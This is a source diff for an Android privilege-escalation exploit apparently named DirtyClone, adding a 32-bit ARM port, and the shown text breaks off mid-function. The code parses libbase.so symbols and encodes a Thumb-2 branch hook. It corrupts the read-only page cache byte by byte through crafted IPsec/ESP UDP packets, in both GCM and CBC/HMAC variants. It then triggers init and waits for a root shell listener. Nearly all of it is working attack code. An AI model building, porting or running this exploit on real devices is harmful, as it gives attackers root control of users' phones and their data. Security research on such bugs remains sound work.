@@ -748,12 +748,20 @@ static const char *TARGET_SYMBOLS[] = {
     NULL
 };
 
-/* Target library paths — APEX location (Android 12+) is checked first since that is where init loads libbase from; /system fallback for pre-APEX devices */
+/* Target library paths — init loads the ABI-matching copy. */
+#if defined(__arm__) && !defined(__aarch64__)
 static const char *LIBBASE_CANDIDATES[] = {
-    "/apex/com.android.base/lib64/libbase.so",  /* APEX module path — primary on Android 12+ (init links against this copy) */
-    "/system/lib64/libbase.so",                  /* Legacy system path — fallback for older devices without APEX */
-    NULL                                         /* Sentinel — terminates candidate list */
+    "/apex/com.android.base/lib/libbase.so",
+    "/system/lib/libbase.so",
+    NULL
 };
+#else
+static const char *LIBBASE_CANDIDATES[] = {
+    "/apex/com.android.base/lib64/libbase.so",
+    "/system/lib64/libbase.so",
+    NULL
+};
+#endif
 
 static const char *resolve_libbase_path(void) {
     for (int i = 0; LIBBASE_CANDIDATES[i]; i++) {
@@ -763,7 +771,11 @@ static const char *resolve_libbase_path(void) {
         }
     }
     log_append("WARNING: libbase.so not found at any candidate path, defaulting to /system\n");
+#if defined(__arm__) && !defined(__aarch64__)
+    return "/system/lib/libbase.so";
+#else
     return "/system/lib64/libbase.so";
+#endif
 }
 
 /* ARM64 RET instruction: return to address in X30/LR (ARMv8-A, C6.2.209) — scanned backward from function end to find epilogue */
@@ -1835,6 +1847,7 @@ Java_com_dirty_clone_Native_nativeGroProbe(
  * ═══════════════════════════════════════════════════════════════════════ */
 
 static uint32_t g_gro_spi;
+static int g_gro_sender_port;
 static int g_gro_delay_us = 2000;
 
 /* Restore point: original bytes of the whole page tail we touch. */
@@ -1928,6 +1941,12 @@ static int gro_write_byte(int fd, int sock, int off, unsigned char desired,
                           uint32_t seq) {
     unsigned char cur = 0;
     if (pread(fd, &cur, 1, off) != 1) return -errno;
+#if defined(__arm__) && !defined(__aarch64__)
+    /* Older 32-bit kernels can complete the UDP receive asynchronously.  Do
+     * not advance the relay until the page-cache byte is observable; this
+     * also turns a non-vulnerable kernel into a bounded, clean abort. */
+    if (cur == desired) return 0;
+#endif
     unsigned char ks = (unsigned char)(cur ^ desired);
     uint16_t nonce = GRO_IV_TAB[ks];
 
@@ -1956,15 +1975,754 @@ static int gro_write_byte(int fd, int sock, int off, unsigned char desired,
     close(pp[0]);
     close(pp[1]);
     if (n1 < 0 || n2 < 0 || n3 != (ssize_t)sizeof(trail)) return -EIO;
+#if defined(__arm__) && !defined(__aarch64__)
+    for (int attempt = 0; attempt < 4; attempt++) {
+        usleep(5000);
+        unsigned char check = 0;
+        if (pread(fd, &check, 1, off) == 1 && check == desired) return 0;
+    }
+    return -EIO;
+#endif
     return 0;
 }
 
-JNIEXPORT jstring JNICALL
-Java_com_dirty_clone_Native_nativeGroRelay(
-    JNIEnv *env, jclass clazz, jint encapPort, jint spiValue,
-    jbyteArray jCore, jint seqStart)
+#if defined(__arm__) && !defined(__aarch64__)
+
+/* The 32-bit libbase build uses Thumb-2 functions.  Keep this parser separate
+ * from the AArch64 parser above: ELF32 symbols carry a Thumb bit in st_value,
+ * and the saved register frame is encoded by a push.w/pop.w pair. */
+typedef struct {
+    off_t func_offset;
+    size_t func_size;
+    uint32_t func_va;
+    uint16_t push_mask;
+    uint32_t stack_alloc;
+    uint8_t prologue[8];
+    uint8_t epilogue[8];
+} arm32_target_t;
+
+static int find_elf_symbol_offset_arm32(int fd, const char *wanted,
+                                        off_t *file_offset, size_t *func_size,
+                                        uint32_t *symbol_vaddr) {
+    Elf32_Ehdr eh;
+    if (pread(fd, &eh, sizeof(eh), 0) != (ssize_t)sizeof(eh)) return -EIO;
+    if (memcmp(eh.e_ident, ELFMAG, SELFMAG) != 0 ||
+        eh.e_ident[EI_CLASS] != ELFCLASS32 || eh.e_machine != EM_ARM)
+        return -ENOEXEC;
+
+    Elf32_Phdr *ph = calloc(eh.e_phnum, sizeof(*ph));
+    Elf32_Shdr *sh = calloc(eh.e_shnum, sizeof(*sh));
+    if (!ph || !sh) { free(ph); free(sh); return -ENOMEM; }
+    for (uint16_t i = 0; i < eh.e_phnum; i++) {
+        if (pread(fd, &ph[i], sizeof(ph[i]),
+                  (off_t)eh.e_phoff + (off_t)i * eh.e_phentsize) !=
+            (ssize_t)sizeof(ph[i])) {
+            free(ph); free(sh); return -EIO;
+        }
+    }
+    for (uint16_t i = 0; i < eh.e_shnum; i++) {
+        if (pread(fd, &sh[i], sizeof(sh[i]),
+                  (off_t)eh.e_shoff + (off_t)i * eh.e_shentsize) !=
+            (ssize_t)sizeof(sh[i])) {
+            free(ph); free(sh); return -EIO;
+        }
+    }
+
+    int result = -ENOENT;
+    for (uint16_t i = 0; i < eh.e_shnum && result < 0; i++) {
+        if (sh[i].sh_type != SHT_DYNSYM ||
+            sh[i].sh_entsize < sizeof(Elf32_Sym) ||
+            sh[i].sh_link >= eh.e_shnum) continue;
+        size_t strsz = (size_t)sh[sh[i].sh_link].sh_size;
+        char *strtab = malloc(strsz ? strsz : 1);
+        if (!strtab) { result = -ENOMEM; break; }
+        if (pread(fd, strtab, strsz, (off_t)sh[sh[i].sh_link].sh_offset) !=
+            (ssize_t)strsz) {
+            free(strtab); result = -EIO; break;
+        }
+        size_t count = (size_t)(sh[i].sh_size / sh[i].sh_entsize);
+        for (size_t j = 0; j < count; j++) {
+            Elf32_Sym sym;
+            if (pread(fd, &sym, sizeof(sym),
+                      (off_t)sh[i].sh_offset + (off_t)j * sh[i].sh_entsize) !=
+                (ssize_t)sizeof(sym)) {
+                result = -EIO; break;
+            }
+            if (sym.st_name >= strsz ||
+                strcmp(strtab + sym.st_name, wanted) != 0) continue;
+
+            uint32_t raw = sym.st_value & ~1U; /* clear Thumb state bit */
+            for (uint16_t k = 0; k < eh.e_phnum; k++) {
+                if (ph[k].p_type != PT_LOAD || raw < ph[k].p_vaddr ||
+                    (uint64_t)raw >= (uint64_t)ph[k].p_vaddr + ph[k].p_filesz)
+                    continue;
+                *file_offset = (off_t)((uint64_t)ph[k].p_offset +
+                                       (raw - ph[k].p_vaddr));
+                *func_size = (size_t)sym.st_size;
+                if (symbol_vaddr) *symbol_vaddr = raw;
+                result = 0;
+                break;
+            }
+            break;
+        }
+        free(strtab);
+    }
+    free(ph);
+    free(sh);
+    return result;
+}
+
+static int parse_arm32_target(int fd, arm32_target_t *target) {
+    static const char *const names[] = {
+        "_ZN7android4base10LogMessageD2Ev",
+        "_ZN7android4base10LogMessageD1Ev",
+        "_ZN7android4base10LogMessage7LogLineEPKcjNS0_11LogSeverityES3_S3_"
+    };
+    memset(target, 0, sizeof(*target));
+    int rc = -ENOENT;
+    for (size_t i = 0; i < sizeof(names) / sizeof(names[0]); i++) {
+        rc = find_elf_symbol_offset_arm32(fd, names[i], &target->func_offset,
+                                          &target->func_size, &target->func_va);
+        if (rc == 0) {
+            log_append("arm32: found %s off=0x%lx va=0x%08x size=%zu\n",
+                       names[i], (long)target->func_offset, target->func_va,
+                       target->func_size);
+            break;
+        }
+    }
+    if (rc != 0) return rc;
+
+    uint32_t push = 0;
+    uint16_t sub = 0;
+    uint16_t mov = 0;
+    if (pread(fd, &push, sizeof(push), target->func_offset) !=
+            (ssize_t)sizeof(push) ||
+        pread(fd, &sub, sizeof(sub), target->func_offset + 4) !=
+            (ssize_t)sizeof(sub) ||
+        pread(fd, &mov, sizeof(mov), target->func_offset + 6) !=
+            (ssize_t)sizeof(mov)) {
+        return -EIO;
+    }
+    /* The ELF file is little-endian: llvm-objdump prints this as e92d 4ff0,
+     * while the uint32_t read from disk is 0x4ff0e92d. */
+    if (push != 0x4ff0e92dU || (sub & 0xff80U) != 0xb080U || mov != 0x4683U) {
+        log_append("arm32: unsupported target prologue %08x %04x %04x\n",
+                   push, sub, mov);
+        return -ENOEXEC;
+    }
+
+    memcpy(target->prologue, &push, 4);
+    memcpy(target->prologue + 4, &sub, 2);
+    memcpy(target->prologue + 6, &mov, 2);
+    /* The push.w register-list mask is the high halfword in the
+     * little-endian uint32_t representation (objdump prints e92d 4ff0). */
+    target->push_mask = (uint16_t)(push >> 16);
+    target->stack_alloc = (uint32_t)(sub & 0x7fU) * 4U;
+
+    uint16_t mov_r0_r11 = 0x4658;
+    uint16_t add_sp = (uint16_t)(0xb000U | (target->stack_alloc / 4U));
+    uint32_t pop = 0xe8bd8000U | (target->push_mask & 0x0fffU);
+    memcpy(target->epilogue, &mov_r0_r11, 2);
+    memcpy(target->epilogue + 2, &add_sp, 2);
+    memcpy(target->epilogue + 4, &pop, 4);
+    log_append("arm32: Thumb prologue push=0x%04x stack=%u epilogue=%08x\n",
+               target->push_mask, target->stack_alloc, pop);
+    return 0;
+}
+
+static int encode_thumb_b_w(uint32_t source, uint32_t target, uint8_t out[4]) {
+    int64_t delta = (int64_t)target - ((int64_t)source + 4);
+    if ((delta & 1) != 0 || delta < -0x1000000LL || delta > 0x0fffffeLL)
+        return -ERANGE;
+    int32_t d = (int32_t)delta;
+    uint32_t sign = ((uint32_t)d >> 24) & 1U;
+    uint32_t i1 = ((uint32_t)d >> 23) & 1U;
+    uint32_t i2 = ((uint32_t)d >> 22) & 1U;
+    uint32_t j1 = (~(i1 ^ sign)) & 1U;
+    uint32_t j2 = (~(i2 ^ sign)) & 1U;
+    uint16_t hi = (uint16_t)(0xf000U | (sign << 10) |
+                             (((uint32_t)d >> 12) & 0x03ffU));
+    uint16_t lo = (uint16_t)(0xb800U | (j1 << 13) | (j2 << 11) |
+                             (((uint32_t)d >> 1) & 0x07ffU));
+    memcpy(out, &hi, 2);
+    memcpy(out + 2, &lo, 2);
+    return 0;
+}
+
+static int is_thumb_b_w(const uint8_t bytes[4]) {
+    uint16_t hi, lo;
+    memcpy(&hi, bytes, 2);
+    memcpy(&lo, bytes + 2, 2);
+    return (hi & 0xf800U) == 0xf000U && (lo & 0xd000U) == 0x9000U;
+}
+
+static jstring nativeGroRelayArm32Cbc(JNIEnv *env, jclass clazz,
+                                      jint encapPort, jint senderPort,
+                                      jint spiValue, jbyteArray jCore,
+                                      jbyteArray jKeyMaterial, jint seqStart);
+
+static jstring nativeGroRelayArm32(JNIEnv *env, jclass clazz,
+                                   jint encapPort, jint senderPort, jint spiValue,
+                                   jbyteArray jCore, jbyteArray jKeyMaterial,
+                                   jint seqStart) {
+    (void)clazz;
+    if ((*env)->GetArrayLength(env, jKeyMaterial) >= 64)
+        return nativeGroRelayArm32Cbc(env, clazz, encapPort, senderPort,
+                                      spiValue, jCore, jKeyMaterial, seqStart);
+    log_clear();
+    if (probe_relay(0) || wait_for_shell_listener(0) == 0) {
+        log_append("DirtyClone listener already active; reboot before rerun\n");
+        return (*env)->NewStringUTF(env, g_log);
+    }
+
+    g_gro_spi = (uint32_t)spiValue;
+    g_gro_sender_port = (int)senderPort;
+    g_gro_delay_us = 5000;
+    uint32_t seq = (uint32_t)seqStart;
+    int fd = -1;
+    int sock = -1;
+    uint8_t *core = NULL;
+    uint8_t *payload = NULL;
+    jsize core_len = (*env)->GetArrayLength(env, jCore);
+    if (core_len < 64 || (core_len % 2) != 0) {
+        log_append("arm32: bad core size %d\n", (int)core_len);
+        goto out;
+    }
+    int core_size = (int)core_len;
+    core = malloc((size_t)core_size);
+    if (!core) { log_append("arm32: core allocation failed\n"); goto out; }
+    (*env)->GetByteArrayRegion(env, jCore, 0, core_len, (jbyte *)core);
+
+    const char *libbase = resolve_libbase_path();
+    log_append("arm32: target %s (ELF32/ARM Thumb-2)\n", libbase);
+    fd = open(libbase, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) {
+        log_append("arm32: open libbase: %s\n", strerror(errno));
+        goto out;
+    }
+
+    arm32_target_t target;
+    if (parse_arm32_target(fd, &target) != 0) {
+        log_append("arm32: target parse failed\n");
+        goto out;
+    }
+    uint8_t current_hook[4] = {0};
+    if (pread(fd, current_hook, sizeof(current_hook), target.func_offset) !=
+        (ssize_t)sizeof(current_hook)) {
+        log_append("arm32: hook read failed\n");
+        goto out;
+    }
+    if (is_thumb_b_w(current_hook)) {
+        log_append("arm32: already patched at ~LogMessage; reboot before rerun\n");
+        goto out;
+    }
+
+    int final_size = (int)sizeof(target.prologue) + core_size +
+                     (int)sizeof(target.epilogue);
+    payload = malloc((size_t)final_size);
+    if (!payload) { log_append("arm32: payload allocation failed\n"); goto out; }
+    memcpy(payload, target.prologue, sizeof(target.prologue));
+    memcpy(payload + sizeof(target.prologue), core, (size_t)core_size);
+    memcpy(payload + sizeof(target.prologue) + core_size,
+           target.epilogue, sizeof(target.epilogue));
+
+    off_t cave_off = 0;
+    size_t cave_size = 0;
+    uint32_t cave_va = 0;
+    const char *cave_name =
+        "_ZN7android4base11InitLoggingEPPcONSt3__18functionIFvNS0_5LogIdENS0_11LogSeverityEPKcS8_jS8_EEEONS4_IFvS8_EEE";
+    if (find_elf_symbol_offset_arm32(fd, cave_name, &cave_off,
+                                     &cave_size, &cave_va) != 0) {
+        log_append("arm32: InitLogging cave not found\n");
+        goto out;
+    }
+
+    long ps = sysconf(_SC_PAGESIZE);
+    if (ps <= 0) { log_append("arm32: invalid page size\n"); goto out; }
+    off_t hook_page = target.func_offset & ~(off_t)(ps - 1);
+    off_t cave_page = cave_off & ~(off_t)(ps - 1);
+    size_t cave_tail = (size_t)(ps - (cave_off - cave_page));
+    if (cave_tail < (size_t)final_size) {
+        off_t next = cave_page + ps;
+        off_t delta = next - cave_off;
+        if (delta <= 0 || (uint64_t)delta >= cave_size ||
+            cave_size - (size_t)delta < (size_t)final_size) {
+            log_append("arm32: InitLogging cave does not fit payload (%zu < %d)\n",
+                       cave_tail, final_size);
+            goto out;
+        }
+        cave_off = next;
+        cave_va += (uint32_t)delta;
+        cave_size -= (size_t)delta;
+        cave_page = cave_off;
+        log_append("arm32: cave advanced to page boundary off=0x%lx va=0x%08x\n",
+                   (long)cave_off, cave_va);
+    }
+    if (cave_size < (size_t)final_size) {
+        log_append("arm32: cave too small (%zu < %d)\n", cave_size, final_size);
+        goto out;
+    }
+
+    /* If a vendor places both symbols on one page, use a cold fallback so the
+     * entry write cannot corrupt the body before init reaches it. */
+    if (cave_page == hook_page) {
+        static const char *const fallbacks[] = {
+            "_ZN13CapturedStdFd5ResetEv",
+            "_ZN7android4base17WriteStringToFileERKNSt3__112basic_stringIcNS1_11char_traitsIcEENS1_9allocatorIcEEEES9_jjjb",
+            "_ZN7android4base27ReceiveFileDescriptorVectorENS0_11borrowed_fdEPvmmPNSt3__16vectorINS0_14unique_fd_implINS0_13DefaultCloserEEENS3_9allocatorIS7_EEEE"
+        };
+        int found = 0;
+        for (size_t i = 0; i < sizeof(fallbacks) / sizeof(fallbacks[0]); i++) {
+            off_t alt_off = 0;
+            size_t alt_size = 0;
+            uint32_t alt_va = 0;
+            if (find_elf_symbol_offset_arm32(fd, fallbacks[i], &alt_off,
+                                             &alt_size, &alt_va) != 0) continue;
+            off_t alt_page = alt_off & ~(off_t)(ps - 1);
+            size_t alt_tail = (size_t)(ps - (alt_off - alt_page));
+            if (alt_page == hook_page || alt_tail < (size_t)final_size ||
+                alt_size < (size_t)final_size) continue;
+            cave_off = alt_off;
+            cave_size = alt_size;
+            cave_va = alt_va;
+            cave_page = alt_page;
+            cave_tail = alt_tail;
+            log_append("arm32: isolated cave %s off=0x%lx va=0x%08x size=%zu\n",
+                       fallbacks[i], (long)cave_off, cave_va, cave_size);
+            found = 1;
+            break;
+        }
+        if (!found) {
+            log_append("arm32: no isolated cold cave available\n");
+            goto out;
+        }
+    }
+
+    uint8_t branch[4];
+    if (encode_thumb_b_w(target.func_va, cave_va, branch) != 0) {
+        log_append("arm32: Thumb branch range failure hook=0x%08x cave=0x%08x\n",
+                   target.func_va, cave_va);
+        goto out;
+    }
+    log_append("arm32: hook=0x%lx va=0x%08x cave=0x%lx va=0x%08x payload=%d\n",
+               (long)target.func_offset, target.func_va, (long)cave_off,
+               cave_va, final_size);
+
+    sock = socket(AF_INET, SOCK_DGRAM, 0);
+    if (sock < 0) { log_append("arm32: socket: %s\n", strerror(errno)); goto out; }
+    /* Match the original DirtyClone sender: leave the native socket
+     * ephemeral.  The IpSecManager endpoint is the destination socket. */
+    struct sockaddr_in dst;
+    memset(&dst, 0, sizeof(dst));
+    dst.sin_family = AF_INET;
+    dst.sin_port = htons((uint16_t)encapPort);
+    dst.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (connect(sock, (struct sockaddr *)&dst, sizeof(dst)) < 0) {
+        log_append("arm32: connect: %s\n", strerror(errno));
+        goto out;
+    }
+
+    free(g_gro_saved);
+    g_gro_saved = NULL;
+    g_gro_saved_len = 0;
+    g_gro_saved_off = -1;
+    free(g_gro_hook_saved);
+    g_gro_hook_saved = NULL;
+    g_gro_hook_saved_len = 0;
+    g_gro_hook_saved_off = -1;
+
+    int cave_len = (int)(ps - (cave_off - cave_page));
+    g_gro_saved = malloc((size_t)cave_len);
+    if (!g_gro_saved || pread(fd, g_gro_saved, (size_t)cave_len, cave_off) != cave_len) {
+        log_append("arm32: cave restore snapshot failed\n");
+        goto out;
+    }
+    g_gro_saved_len = cave_len;
+    g_gro_saved_off = cave_off;
+    snprintf(g_gro_saved_path, sizeof(g_gro_saved_path), "%s", libbase);
+
+    int hook_len = (int)(ps - (target.func_offset - hook_page));
+    g_gro_hook_saved = malloc((size_t)hook_len);
+    if (!g_gro_hook_saved ||
+        pread(fd, g_gro_hook_saved, (size_t)hook_len, target.func_offset) != hook_len) {
+        log_append("arm32: hook restore snapshot failed\n");
+        goto out;
+    }
+    g_gro_hook_saved_len = hook_len;
+    g_gro_hook_saved_off = target.func_offset;
+    log_append("arm32: restore points cave=%d hook=%d bytes\n", cave_len, hook_len);
+
+    int fails = 0;
+    for (int i = 0; i < final_size; i++) {
+        if (gro_write_byte(fd, sock, (int)cave_off + i, payload[i], ++seq) < 0) {
+            fails++;
+            if (fails >= 3) {
+                log_append("arm32: page-cache write did not verify; aborting before hook (reboot required)\n");
+                goto out;
+            }
+        }
+        usleep(g_gro_delay_us);
+    }
+    int page_fill = 0;
+    if (g_gro_saved_len > final_size) {
+        for (int i = final_size; i < g_gro_saved_len; i++) {
+            if (gro_write_byte(fd, sock, (int)cave_off + i,
+                               g_gro_saved[i], ++seq) < 0) {
+                fails++;
+                if (fails >= 3) {
+                    log_append("arm32: cave-page repair did not verify; aborting before hook (reboot required)\n");
+                    goto out;
+                }
+            }
+            page_fill++;
+            usleep(g_gro_delay_us);
+        }
+    }
+    log_append("arm32: body written %d + page fill %d (%d failures)\n",
+               final_size, page_fill, fails);
+
+    for (int i = 0; i < 4; i++) {
+        if (gro_write_byte(fd, sock, (int)target.func_offset + i,
+                           branch[i], ++seq) < 0) {
+            fails++;
+            if (fails >= 3) {
+                log_append("arm32: hook branch did not verify; refusing trigger (reboot required)\n");
+                goto out;
+            }
+        }
+        usleep(g_gro_delay_us);
+    }
+    int hook_repair = 0;
+    for (off_t off = target.func_offset + 4;
+         off < hook_page + ps; off++) {
+        off_t rel = off - target.func_offset;
+        if (rel < 0 || rel >= g_gro_hook_saved_len) { fails++; break; }
+        if (gro_write_byte(fd, sock, (int)off, g_gro_hook_saved[rel], ++seq) < 0)
+            fails++;
+        if (fails >= 3) {
+            log_append("arm32: hook repair did not verify; refusing trigger (reboot required)\n");
+            goto out;
+        }
+        hook_repair++;
+        usleep(g_gro_delay_us);
+    }
+    log_append("arm32: entry branch %02x%02x%02x%02x, hook repair %d (%d failures)\n",
+               branch[0], branch[1], branch[2], branch[3], hook_repair, fails);
+
+    usleep(200000);
+    uint8_t got_branch[4] = {0};
+    if (pread(fd, got_branch, sizeof(got_branch), target.func_offset) !=
+        (ssize_t)sizeof(got_branch)) {
+        log_append("arm32: hook verification read failed\n");
+        goto out;
+    }
+    int cave_mismatches = 0;
+    uint8_t *cave_now = malloc((size_t)cave_len);
+    if (!cave_now || pread(fd, cave_now, (size_t)cave_len, cave_off) != cave_len) {
+        cave_mismatches = 1;
+    } else {
+        for (int i = 0; i < cave_len; i++) {
+            uint8_t expected = i < final_size ? payload[i] : g_gro_saved[i];
+            if (cave_now[i] != expected) cave_mismatches++;
+        }
+    }
+    free(cave_now);
+    int hook_mismatches = 0;
+    uint8_t *hook_now = malloc((size_t)hook_len);
+    if (!hook_now || pread(fd, hook_now, (size_t)hook_len, target.func_offset) != hook_len) {
+        hook_mismatches = 1;
+    } else {
+        for (int i = 0; i < hook_len; i++) {
+            uint8_t expected = i < 4 ? branch[i] : g_gro_hook_saved[i];
+            if (hook_now[i] != expected) hook_mismatches++;
+        }
+    }
+    free(hook_now);
+    log_append("arm32: verify branch=%02x%02x%02x%02x cave_mismatches=%d hook_mismatches=%d\n",
+               got_branch[0], got_branch[1], got_branch[2], got_branch[3],
+               cave_mismatches, hook_mismatches);
+    if (memcmp(got_branch, branch, 4) != 0 || cave_mismatches || hook_mismatches) {
+        log_append("arm32: refusing init trigger because page integrity is not clean\n");
+        goto out;
+    }
+
+    trigger_init_reap();
+    usleep(250000);
+    int shell_ready = wait_for_shell_listener(5000);
+    log_append("arm32: shell listener=%s\n", shell_ready == 0 ? "ready" : "timeout");
+    log_append("arm32: triggered init; entry %s\n",
+               shell_ready == 0 ? "LIVE" : "WAIT_TIMEOUT");
+
+out:
+    if (sock >= 0) close(sock);
+    if (fd >= 0) close(fd);
+    free(payload);
+    free(core);
+    return (*env)->NewStringUTF(env, g_log);
+}
+
+/* Android 10's 4.9 XFRM implementation accepts the authenticated CBC
+ * transform used by the original public-IpSec proof, while the newer GCM
+ * packet path is rejected before decrypt on some vendor builds.  The ARM32
+ * port therefore uses CBC/HMAC when Java supplies the 64-byte key material. */
+static jstring nativeGroRelayArm32Cbc(JNIEnv *env, jclass clazz,
+                                      jint encapPort, jint senderPort,
+                                      jint spiValue, jbyteArray jCore,
+                                      jbyteArray jKeyMaterial, jint seqStart) {
+    (void)clazz;
+    log_clear();
+    if (probe_relay(0) || wait_for_shell_listener(0) == 0) {
+        log_append("DirtyClone listener already active; reboot before rerun\n");
+        return (*env)->NewStringUTF(env, g_log);
+    }
+
+    g_gro_spi = (uint32_t)spiValue;
+    g_gro_sender_port = (int)senderPort;
+    uint32_t seq = (uint32_t)seqStart;
+    int fd = -1;
+    int sock = -1;
+    uint8_t *core = NULL;
+    uint8_t *payload = NULL;
+    uint8_t *cave_old = NULL;
+    jbyte *key_bytes = NULL;
+
+    jsize core_len = (*env)->GetArrayLength(env, jCore);
+    jsize key_len = (*env)->GetArrayLength(env, jKeyMaterial);
+    if (core_len < 64 || (core_len % 2) != 0 || key_len < 64) {
+        log_append("arm32-cbc: invalid core/key size %d/%d\n",
+                   (int)core_len, (int)key_len);
+        goto out;
+    }
+    int core_size = (int)core_len;
+    core = malloc((size_t)core_size);
+    if (!core) { log_append("arm32-cbc: core allocation failed\n"); goto out; }
+    (*env)->GetByteArrayRegion(env, jCore, 0, core_len, (jbyte *)core);
+    key_bytes = (*env)->GetByteArrayElements(env, jKeyMaterial, NULL);
+    if (!key_bytes) { log_append("arm32-cbc: key access failed\n"); goto out; }
+
+    uint8_t aes_key[32];
+    uint8_t hmac_key[32];
+    memcpy(aes_key, key_bytes, sizeof(aes_key));
+    memcpy(hmac_key, key_bytes + sizeof(aes_key), sizeof(hmac_key));
+    (*env)->ReleaseByteArrayElements(env, jKeyMaterial, key_bytes, JNI_ABORT);
+    key_bytes = NULL;
+    aes256_key_expand(aes_key);
+    aes256_prepare_decrypt_keys();
+
+    const char *libbase = resolve_libbase_path();
+    log_append("arm32-cbc: target %s (ELF32/ARM Thumb-2)\n", libbase);
+    fd = open(libbase, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) {
+        log_append("arm32-cbc: open libbase: %s\n", strerror(errno));
+        goto out;
+    }
+
+    arm32_target_t target;
+    if (parse_arm32_target(fd, &target) != 0) {
+        log_append("arm32-cbc: target parse failed\n");
+        goto out;
+    }
+    uint8_t current_hook[4] = {0};
+    if (pread(fd, current_hook, sizeof(current_hook), target.func_offset) !=
+        (ssize_t)sizeof(current_hook)) {
+        log_append("arm32-cbc: hook read failed\n");
+        goto out;
+    }
+    if (is_thumb_b_w(current_hook)) {
+        log_append("arm32-cbc: already patched at ~LogMessage; reboot first\n");
+        goto out;
+    }
+
+    int final_size = (int)sizeof(target.prologue) + core_size +
+                     (int)sizeof(target.epilogue);
+    int write_size = (final_size + 15) & ~15;
+    payload = calloc(1, (size_t)write_size);
+    if (!payload) { log_append("arm32-cbc: payload allocation failed\n"); goto out; }
+    memcpy(payload, target.prologue, sizeof(target.prologue));
+    memcpy(payload + sizeof(target.prologue), core, (size_t)core_size);
+
+    off_t cave_off = 0;
+    size_t cave_size = 0;
+    uint32_t cave_va = 0;
+    const char *cave_name =
+        "_ZN7android4base11InitLoggingEPPcONSt3__18functionIFvNS0_5LogIdENS0_11LogSeverityEPKcS8_jS8_EEEONS4_IFvS8_EEE";
+    if (find_elf_symbol_offset_arm32(fd, cave_name, &cave_off,
+                                     &cave_size, &cave_va) != 0) {
+        log_append("arm32-cbc: InitLogging cave not found\n");
+        goto out;
+    }
+
+    long ps = sysconf(_SC_PAGESIZE);
+    if (ps <= 0) { log_append("arm32-cbc: invalid page size\n"); goto out; }
+    off_t hook_page = target.func_offset & ~(off_t)(ps - 1);
+    off_t cave_page = cave_off & ~(off_t)(ps - 1);
+    size_t cave_tail = (size_t)(ps - (cave_off - cave_page));
+    if (cave_tail < (size_t)write_size) {
+        off_t next = cave_page + ps;
+        off_t delta = next - cave_off;
+        if (delta <= 0 || (uint64_t)delta >= cave_size ||
+            cave_size - (size_t)delta < (size_t)write_size) {
+            log_append("arm32-cbc: cave does not fit payload (%zu < %d)\n",
+                       cave_tail, write_size);
+            goto out;
+        }
+        cave_off = next;
+        cave_va += (uint32_t)delta;
+        cave_size -= (size_t)delta;
+        cave_page = cave_off;
+    }
+    if (cave_size < (size_t)write_size) {
+        log_append("arm32-cbc: cave too small (%zu < %d)\n",
+                   cave_size, write_size);
+        goto out;
+    }
+
+    if (cave_page == hook_page) {
+        static const char *const fallbacks[] = {
+            "_ZN13CapturedStdFd5ResetEv",
+            "_ZN7android4base17WriteStringToFileERKNSt3__112basic_stringIcNS1_11char_traitsIcEENS1_9allocatorIcEEEES9_jjjb",
+            "_ZN7android4base27ReceiveFileDescriptorVectorENS0_11borrowed_fdEPvmmPNSt3__16vectorINS0_14unique_fd_implINS0_13DefaultCloserEEENS3_9allocatorIS7_EEEE"
+        };
+        int found = 0;
+        for (size_t i = 0; i < sizeof(fallbacks) / sizeof(fallbacks[0]); i++) {
+            off_t alt_off = 0;
+            size_t alt_size = 0;
+            uint32_t alt_va = 0;
+            if (find_elf_symbol_offset_arm32(fd, fallbacks[i], &alt_off,
+                                             &alt_size, &alt_va) != 0) continue;
+            off_t alt_page = alt_off & ~(off_t)(ps - 1);
+            size_t alt_tail = (size_t)(ps - (alt_off - alt_page));
+            if (alt_page == hook_page || alt_tail < (size_t)write_size ||
+                alt_size < (size_t)write_size) continue;
+            cave_off = alt_off;
+            cave_size = alt_size;
+            cave_va = alt_va;
+            cave_page = alt_page;
+            found = 1;
+            log_append("arm32-cbc: isolated cave %s off=0x%lx va=0x%08x\n",
+                       fallbacks[i], (long)cave_off, cave_va);
+            break;
+        }
+        if (!found) {
+            log_append("arm32-cbc: no isolated cave available\n");
+            goto out;
+        }
+    }
+
+    cave_old = malloc((size_t)write_size);
+    if (!cave_old || pread(fd, cave_old, (size_t)write_size, cave_off) != write_size) {
+        log_append("arm32-cbc: cave snapshot failed\n");
+        goto out;
+    }
+    if (final_size < write_size)
+        memcpy(payload + final_size, cave_old + final_size,
+               (size_t)(write_size - final_size));
+
+    uint8_t branch[4];
+    if (encode_thumb_b_w(target.func_va, cave_va, branch) != 0) {
+        log_append("arm32-cbc: Thumb branch range failure\n");
+        goto out;
+    }
+    off_t hook_block_off = target.func_offset & ~(off_t)15;
+    int hook_delta = (int)(target.func_offset - hook_block_off);
+    if (hook_delta < 0 || hook_delta + 4 > 16) {
+        log_append("arm32-cbc: hook is not contained in a CBC block\n");
+        goto out;
+    }
+    uint8_t hook_old[16];
+    uint8_t hook_new[16];
+    if (pread(fd, hook_old, sizeof(hook_old), hook_block_off) !=
+        (ssize_t)sizeof(hook_old)) {
+        log_append("arm32-cbc: hook block read failed\n");
+        goto out;
+    }
+    memcpy(hook_new, hook_old, sizeof(hook_new));
+    memcpy(hook_new + hook_delta, branch, sizeof(branch));
+
+    log_append("arm32-cbc: hook=0x%lx cave=0x%lx payload=%d padded=%d\n",
+               (long)target.func_offset, (long)cave_off, final_size, write_size);
+    /* The Android 10 runner that works on legacy devices leaves the native
+     * sender ephemeral.  The Java remote-port argument is for the XFRM
+     * encapsulation endpoint; binding the native socket to it makes the
+     * Redmi's 4.9 input state reject the ESP packet as a protocol error. */
+    sock = create_udp_socket((int)encapPort, 0);
+    if (sock < 0) { log_append("arm32-cbc: UDP setup failed\n"); goto out; }
+
+    int failures = 0;
+    for (int off = 0; off < write_size; off += 16) {
+        int rc = do_cbc_block_splice(fd, (int)cave_off + off,
+                                     cave_old + off, payload + off,
+                                     hmac_key, 32, 16, g_gro_spi, ++seq, sock);
+        if (rc < 0) failures++;
+        usleep(5000);
+    }
+    log_append("arm32-cbc: cave blocks=%d failures=%d\n", write_size / 16, failures);
+    if (failures) {
+        log_append("arm32-cbc: refusing hook activation; reboot required\n");
+        goto out;
+    }
+
+    int hook_rc = do_cbc_block_splice(fd, (int)hook_block_off,
+                                      hook_old, hook_new, hmac_key, 32, 16,
+                                      g_gro_spi, ++seq, sock);
+    usleep(150000);
+    if (hook_rc < 0) {
+        log_append("arm32-cbc: hook block write failed; reboot required\n");
+        goto out;
+    }
+
+    uint8_t cave_now[512];
